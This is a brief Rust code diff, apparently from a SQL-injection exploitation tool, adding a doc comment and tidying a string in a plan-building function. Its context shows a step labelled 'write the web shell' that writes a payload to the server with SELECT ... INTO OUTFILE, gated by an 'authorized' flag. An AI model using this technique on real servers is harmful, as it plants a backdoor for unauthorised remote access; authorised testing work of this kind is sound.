@@ -81,6 +81,7 @@ impl OsPlan {
         }
     }
 
+    /// Append a step that is always probed by the caller.
     pub fn push(&mut self, intent: &str, sql: String) {
         self.steps.push(OsStep {
             intent: intent.to_string(),
@@ -355,7 +356,7 @@ pub fn web_plan(dbms: &str, authorized: bool, path: &str) -> OsPlan {
             p.push_probeless(
                 "write the web shell",
                 format!("SELECT {} INTO OUTFILE {}", lit_body(body), lit(path)),
-                Some(format!("SELECT 1")),
+                Some("SELECT 1".to_string()),
             );
             p.push_probeless(
                 "note: OUTFILE cannot overwrite — the undo step is a manual delete",
